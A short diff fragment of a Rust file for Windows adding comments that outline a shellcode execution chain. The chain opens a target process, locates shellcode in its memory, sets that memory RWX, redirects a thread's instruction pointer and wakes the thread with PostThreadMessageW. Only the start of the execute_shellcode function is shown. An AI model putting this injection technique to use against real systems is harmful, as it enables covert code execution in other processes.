@@ -17,6 +17,15 @@ use windows::Win32::UI::WindowsAndMessaging::{PostThreadMessageW, WM_NULL};
 
 const CHUNK_SIZE: usize = 1024 * 1024;
 
+
+// Function responsible to execute the full chain
+// Some function calls are unneeded but usefully for debugging
+// 1. Opens a handle to a process
+// 2. Finds the Shellcode in the target process memory
+// 3. Changes protection of that memory region to RWX, using only RX causes and application crash during my tests, maybe I missed something
+// 4. Gets the main Thread ID
+// 5. Changes the RIP of the give Thread
+// 6. PostThreadMessageW to Wake up the thread that received the message this was added for consistency as without it made the technique less reliable
 pub fn execute_shellcode(process_id: u32, shellcode: &mut Vec<u8>, cdb_path: U16CString) -> bool {
     let process_handle: HANDLE = unsafe {
         match OpenProcess(
